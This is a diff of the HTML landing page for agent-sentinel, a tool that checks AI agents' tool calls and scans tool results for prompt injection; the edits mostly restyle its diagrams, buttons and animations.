+      <p class="band__line band__line--lit"><span class="band__run">Checked on the way out. Scanned on the way back. Checked on the way out. Scanned on the way back. Checked on the way out. Scanned on the way back. Checked on the way out. Scanned on the way back. Checked on the way out. Scanned on the way back.</span></p>
+    </div>
     <div class="container">
       <header class="section__head">
         <p class="eyebrow"><span class="eyebrow__num">03</span> How it works</p>
@@ -591,42 +679,42 @@ agent-sentinel demo</code></pre>
         <p class="section__lead">agent-sentinel sits between the agent and the tool server: as a proxy in front of a stdio MCP server, as Claude Code hooks, or inside your own Python agent. Requests are <span class="hl hl--mint">checked on the way out</span>. Results are <span class="hl hl--cyan">scanned on the way back</span>.</p>
       </header>
 
-      <figure class="diagram">
+      <figure class="diagram" data-motion>
         <svg class="diagram__svg diagram__svg--wide" viewBox="0 0 1000 340" role="img" aria-labelledby="dg-wide-title dg-wide-desc" focusable="false">
           <title id="dg-wide-title">How agent-sentinel sits between an AI agent and a tool server</title>
           <desc id="dg-wide-desc">The AI agent sends a tool call to agent-sentinel. Step 1, the policy check, decides whether the call is allowed, and only an allowed call goes on to the tool server. The tool result comes back through step 2, the injection scan, and only a scanned result returns to the agent. Step 3, the audit log, records every decision.</desc>
 
-          <rect class="dg-shadow" x="18" y="70" width="160" height="160"/>
           <rect class="dg-box" x="12" y="64" width="160" height="160"/>
           <text class="dg-title dg-center" x="92" y="141">AI agent</text>
           <text class="dg-sub dg-center" x="92" y="162">model and client</text>
 
-          <rect class="dg-shadow dg-shadow--cyan" x="298" y="32" width="420" height="292"/>
           <rect class="dg-core" x="290" y="24" width="420" height="292"/>
-          <g transform="rotate(-2 386 26)">
+          <g>
             <rect class="dg-tag" x="310" y="10" width="152" height="30"/>
             <text class="dg-name dg-center" x="386" y="30">agent-sentinel</text>
           </g>
 
           <rect class="dg-chip" x="314" y="76" width="372" height="60"/>
+          <rect class="dg-lit dg-lit--1" x="314" y="76" width="372" height="60"/>
           <rect class="dg-num dg-num--1" x="328" y="92" width="28" height="28"/>
           <text class="dg-num-text" x="342" y="111">1</text>
           <text class="dg-title" x="370" y="102">Policy check</text>
           <text class="dg-sub" x="370" y="121">allow, ask a human, or block</text>
 
           <rect class="dg-chip" x="314" y="152" width="372" height="60"/>
+          <rect class="dg-lit dg-lit--2" x="314" y="152" width="372" height="60"/>
           <rect class="dg-num dg-num--2" x="328" y="168" width="28" height="28"/>
           <text class="dg-num-text" x="342" y="187">2</text>
           <text class="dg-title" x="370" y="178">Injection scan</text>
           <text class="dg-sub" x="370" y="197">before the model reads a result</text>
 
           <rect class="dg-chip" x="314" y="228" width="372" height="60"/>
+          <rect class="dg-lit dg-lit--3" x="314" y="228" width="372" height="60"/>
           <rect class="dg-num dg-num--3" x="328" y="244" width="28" height="28"/>
           <text class="dg-num-text" x="342" y="263">3</text>
           <text class="dg-title" x="370" y="254">Audit log</text>
           <text class="dg-sub" x="370" y="273">one JSON line per decision</text>
 
-          <rect class="dg-shadow" x="834" y="70" width="160" height="160"/>
           <rect class="dg-box" x="828" y="64" width="160" height="160"/>
           <text class="dg-title dg-center" x="908" y="141">Tool server</text>
           <text class="dg-sub dg-center" x="908" y="162">MCP or your code</text>
@@ -646,13 +734,16 @@ agent-sentinel demo</code></pre>
           <text class="dg-flow-label" x="231" y="168">scanned result</text>
           <path class="dg-flow" d="M290 182 H189"/>
           <path class="dg-head" d="M189 175l-11 7 11 7z"/>
+          <circle class="dg-dot dg-dot--a" cx="172" cy="106" r="7"/>
+          <circle class="dg-dot dg-dot--b" cx="710" cy="106" r="7"/>
+          <circle class="dg-dot dg-dot--c" cx="828" cy="182" r="7"/>
+          <circle class="dg-dot dg-dot--d" cx="290" cy="182" r="7"/>
         </svg>
 
         <svg class="diagram__svg diagram__svg--tall" viewBox="0 0 344 562" role="img" aria-labelledby="dg-tall-title dg-tall-desc" focusable="false">
           <title id="dg-tall-title">How agent-sentinel sits between an AI agent and a tool server</title>
           <desc id="dg-tall-desc">The AI agent sends a tool call to agent-sentinel. Step 1, the policy check, decides whether the call is allowed, and only an allowed call goes on to the tool server. The tool result comes back through step 2, the injection scan, and only a scanned result returns to the agent. Step 3, the audit log, records every decision.</desc>
 
-          <rect class="dg-shadow" x="76" y="18" width="200" height="60"/>
           <rect class="dg-box" x="70" y="12" width="200" height="60"/>
           <text class="dg-title dg-center" x="170" y="40">AI agent</text>
           <text class="dg-sub dg-center" x="170" y="58">model and client</text>
@@ -664,24 +755,26 @@ agent-sentinel demo</code></pre>
           <path class="dg-flow" d="M220 140 V89"/>
           <path class="dg-head" d="M213 89l7-11 7 11z"/>
 
-          <rect class="dg-shadow dg-shadow--cyan" x="24" y="148" width="308" height="280"/>
           <rect class="dg-core" x="16" y="140" width="308" height="280"/>
           <rect class="dg-tag" x="32" y="154" width="150" height="28"/>
           <text class="dg-name dg-center" x="107" y="173">agent-sentinel</text>
 
           <rect class="dg-chip" x="32" y="194" width="276" height="62"/>
+          <rect class="dg-lit dg-lit--1" x="32" y="194" width="276" height="62"/>
           <rect class="dg-num dg-num--1" x="46" y="211" width="28" height="28"/>
           <text class="dg-num-text" x="60" y="230">1</text>
           <text class="dg-title" x="88" y="221">Policy check</text>
           <text class="dg-sub" x="88" y="240">allow, ask a human, or block</text>
 
           <rect class="dg-chip" x="32" y="268" width="276" height="62"/>
+          <rect class="dg-lit dg-lit--2" x="32" y="268" width="276" height="62"/>
           <rect class="dg-num dg-num--2" x="46" y="285" width="28" height="28"/>
           <text class="dg-num-text" x="60" y="304">2</text>
           <text class="dg-title" x="88" y="295">Injection scan</text>
           <text class="dg-sub" x="88" y="314">before the model reads a result</text>
 
           <rect class="dg-chip" x="32" y="342" width="276" height="62"/>
+          <rect class="dg-lit dg-lit--3" x="32" y="342" width="276" height="62"/>
           <rect class="dg-num dg-num--3" x="46" y="359" width="28" height="28"/>
           <text class="dg-num-text" x="60" y="378">3</text>
           <text class="dg-title" x="88" y="369">Audit log</text>
@@ -694,10 +787,13 @@ agent-sentinel demo</code></pre>
           <path class="dg-flow" d="M220 490 V439"/>
           <path class="dg-head" d="M213 439l7-11 7 11z"/>
 
-          <rect class="dg-shadow" x="76" y="496" width="200" height="60"/>
           <rect class="dg-box" x="70" y="490" width="200" height="60"/>
           <text class="dg-title dg-center" x="170" y="518">Tool server</text>
           <text class="dg-sub dg-center" x="170" y="536">MCP or your code</text>
+          <circle class="dg-dot dg-dot--a" cx="120" cy="72" r="7"/>
+          <circle class="dg-dot dg-dot--b" cx="120" cy="420" r="7"/>
+          <circle class="dg-dot dg-dot--c" cx="220" cy="490" r="7"/>
+          <circle class="dg-dot dg-dot--d" cx="220" cy="140" r="7"/>
         </svg>
       </figure>
 
@@ -722,8 +818,8 @@ agent-sentinel demo</code></pre>
       <div class="demo">
         <h3 class="demo__title">The demo, six tool calls</h3>
         <p class="demo__lead">Run <code><span class="nowrap">agent-sentinel</span> demo</code> and a pretend agent makes six calls through the library, then more through the proxy in front of a fake MCP server. This is what agent-sentinel decides for the first six, one call per line.</p>
-        <p class="scribble scribble--demo">four blocked, two allowed <svg class="scribble__arrow" aria-hidden="true" focusable="false" viewBox="0 0 44 36" width="44" height="36"><use href="#i-scribble"/></svg></p>
-        <div class="terminal" role="group" aria-label="Output of agent-sentinel demo, first part">
+        <p class="tag-note tag-note--demo">four blocked, two allowed <svg class="tag-note__arrow" aria-hidden="true" focusable="false" width="16" height="16"><use href="#i-corner"/></svg></p>
+        <div class="terminal" role="group" aria-label="Output of agent-sentinel demo, first part" data-motion data-typing>
           <div class="terminal__bar">
             <span class="terminal__dots" aria-hidden="true"><span></span><span></span><span></span></span>
             <span class="terminal__title">agent-sentinel demo</span>
@@ -1350,8 +1446,8 @@ agent-sentinel scan page.html</code></pre>
       </div>
 
       <div class="cta-row">
-        <a class="btn btn--ghost" href="https://github.com/FarooqAzamdogar/agent-sentinel/blob/main/SECURITY.md" rel="noopener">Read SECURITY.md</a>
-        <a class="btn btn--ghost" href="https://github.com/FarooqAzamdogar/agent-sentinel/security" rel="noopener">Report a vulnerability privately</a>
+        <a class="btn" href="https://github.com/FarooqAzamdogar/agent-sentinel/blob/main/SECURITY.md" rel="noopener"><span class="btn__label">Read SECURITY.md</span><span class="btn__cap"><svg class="icon" aria-hidden="true" focusable="false" width="16" height="16"><use href="#i-arrow"/></svg></span></a>
+        <a class="btn" href="https://github.com/FarooqAzamdogar/agent-sentinel/security" rel="noopener"><span class="btn__label">Report a vulnerability privately</span><span class="btn__cap"><svg class="icon" aria-hidden="true" focusable="false" width="16" height="16"><use href="#i-arrow"/></svg></span></a>
         <p class="cta-row__note">Please do not open a public issue for a security problem. Use the repository's Security tab.</p>
       </div>
     </div>
@@ -1531,12 +1627,9 @@ agent-sentinel scan page.html</code></pre>
             <pre tabindex="0"><code>python -m unittest discover tests -v</code></pre>
           </div>
           <div class="btn-row">
-            <a class="btn btn--primary" href="https://github.com/FarooqAzamdogar/agent-sentinel/blob/main/CONTRIBUTING.md" rel="noopener">Read CONTRIBUTING.md</a>
-            <a class="btn btn--ghost" href="https://github.com/FarooqAzamdogar/agent-sentinel/issues" rel="noopener">Open issues</a>
-            <a class="btn btn--ghost" href="https://github.com/FarooqAzamdogar/agent-sentinel" rel="noopener">
-              <svg class="icon" aria-hidden="true" focusable="false" width="16" height="16"><use href="#i-star"/></svg>
-              Star the repo
-            </a>
+            <a class="btn btn--primary" href="https://github.com/FarooqAzamdogar/agent-sentinel/blob/main/CONTRIBUTING.md" rel="noopener"><span class="btn__label">Read CONTRIBUTING.md</span><span class="btn__cap"><svg class="icon" aria-hidden="true" focusable="false" width="16" height="16"><use href="#i-arrow"/></svg></span></a>
+            <a class="btn" href="https://github.com/FarooqAzamdogar/agent-sentinel/issues" rel="noopener"><span class="btn__label">Open issues</span><span class="btn__cap"><svg class="icon" aria-hidden="true" focusable="false" width="16" height="16"><use href="#i-arrow"/></svg></span></a>
+            <a class="btn" href="https://github.com/FarooqAzamdogar/agent-sentinel" rel="noopener"><span class="btn__cap btn__cap--start"><svg class="icon" aria-hidden="true" focusable="false" width="16" height="16"><use href="#i-star"/></svg></span><span class="btn__label">Star the repo</span></a>
           </div>
         </div>
       </div>
@@ -1666,6 +1759,7 @@ agent-sentinel scan page.html</code></pre>
   <section class="cta" aria-labelledby="cta-title">
     <div class="container">
       <div class="cta__panel">
+        <div class="cta__sky" aria-hidden="true"><div class="cta__light light"><span class="light__core"></span><span class="light__px light__px--a"></span><span class="light__px light__px--b"></span><span class="light__px light__px--c"></span></div><svg class="cta__shield" focusable="false" width="240" height="240"><use href="#i-shield-gloss"/></svg></div>
         <div class="cta__copy">
           <h2 id="cta-title">Watch it block an attack on your own machine.</h2>
           <p>Install it, run the demo, and read the audit log. It runs locally, with no telemetry and no network calls.</p>
@@ -1683,13 +1777,8 @@ agent-sentinel scan page.html</code></pre>
 agent-sentinel demo</code></pre>
           </div>
           <div class="btn-row">
-            <a class="btn btn--primary" href="#protect">Next: protect your agent
-              <svg class="icon" aria-hidden="true" focusable="false" width="16" height="16"><use href="#i-up"/></svg>
-            </a>
-            <a class="btn btn--ghost" href="https://github.com/FarooqAzamdogar/agent-sentinel" rel="noopener">
-              <svg class="icon icon--fill" aria-hidden="true" focusable="false" width="16" height="16"><use href="#i-github"/></svg>
-              View on GitHub
-            </a>
+            <a class="btn btn--primary" href="#protect"><span class="btn__label">Next: protect your agent</span><span class="btn__cap"><svg class="icon" aria-hidden="true" focusable="false" width="16" height="16"><use href="#i-up"/></svg></span></a>
+            <a class="btn" href="https://github.com/FarooqAzamdogar/agent-sentinel" rel="noopener"><span class="btn__cap btn__cap--start"><svg class="icon icon--fill" aria-hidden="true" focusable="false" width="16" height="16"><use href="#i-github"/></svg></span><span class="btn__label">View on GitHub</span></a>
           </div>
         </div>
       </div>
@@ -1702,7 +1791,7 @@ agent-sentinel demo</code></pre>
   <div class="container site-footer__inner">
     <div class="site-footer__brand">
       <a class="brand" href="#top" aria-label="agent-sentinel, back to top">
-        <span class="brand__mark"><svg class="icon" aria-hidden="true" focusable="false" width="24" height="24"><use href="#i-shield"/></svg></span>
+        <span class="brand__mark"><svg class="brand__shield" aria-hidden="true" focusable="false" width="24" height="24"><use href="#i-shield-lit"/></svg></span>
         <span class="brand__name">agent-sentinel</span>
       </a>
       <p>A security layer between an AI agent and the tools it uses. Version 0.6.0, alpha.</p>
